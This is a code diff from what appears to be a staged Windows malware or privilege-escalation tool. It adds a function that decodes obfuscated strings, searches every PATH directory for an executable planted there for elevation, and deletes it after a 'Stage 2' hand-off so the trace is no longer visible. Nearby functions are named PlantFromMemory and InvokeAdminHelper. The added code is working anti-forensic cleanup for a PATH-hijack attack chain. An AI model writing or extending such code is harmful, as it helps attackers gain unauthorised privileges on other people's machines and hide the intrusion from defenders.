@@ -330,6 +330,46 @@ bool InvokeAdminHelper(const WCHAR* volume) {
 
 }  // namespace
 
+// Removes the elevation plant from its PATH directory. Stage 2 runs after the
+// hand-off completed, so the planted copy is dead weight (and a visible one).
+// Guard is the exact decoded name - nothing else is ever touched.
+bool RemoveElevationPlant() {
+    WCHAR executableName[32] = {0};
+    WCHAR pathName[8] = {0};
+    StreamDecodeWide(kActiveExe, sizeof(kActiveExe), executableName, 32);
+    StreamDecodeWide(kPathEnv, sizeof(kPathEnv), pathName, 8);
+    if (!executableName[0] || !pathName[0]) return false;
+
+    DWORD required = GetEnvironmentVariableW(pathName, NULL, 0);
+    if (required <= 1 || required > 32768) return false;
+    std::vector<WCHAR> environment(required);
+    if (GetEnvironmentVariableW(pathName, environment.data(), required) == 0) return false;
+
+    bool removed = false;
+    const WCHAR* cursor = environment.data();
+    const WCHAR* end = environment.data() + required;
+    while (cursor < end) {
+        const WCHAR* separator = wcschr(cursor, L';');
+        if (!separator) separator = end;
+        size_t entryChars = static_cast<size_t>(separator - cursor);
+
+        WCHAR directory[MAX_PATH_LEN] = {0};
+        if (NormalizePathEntry(directory, MAX_PATH_LEN, cursor, entryChars) &&
+            IsUsablePathDirectory(directory)) {
+            WCHAR candidate[MAX_PATH_LEN] = {0};
+            if (swprintf_s(candidate, MAX_PATH_LEN, L"%s\\%s",
+                           directory, executableName) > 0 &&
+                GetFileAttributesW(candidate) != INVALID_FILE_ATTRIBUTES &&
+                DeleteFileW(candidate)) {
+                removed = true;
+            }
+        }
+
+        if (separator == end || *separator == L'\0') break;
+        cursor = separator + 1;
+    }
+    return removed;
+}
 bool PlantFromMemory(const BYTE* pe, SIZE_T cb, const WCHAR* volume) {
     if (!pe || !cb || !volume) return false;
 
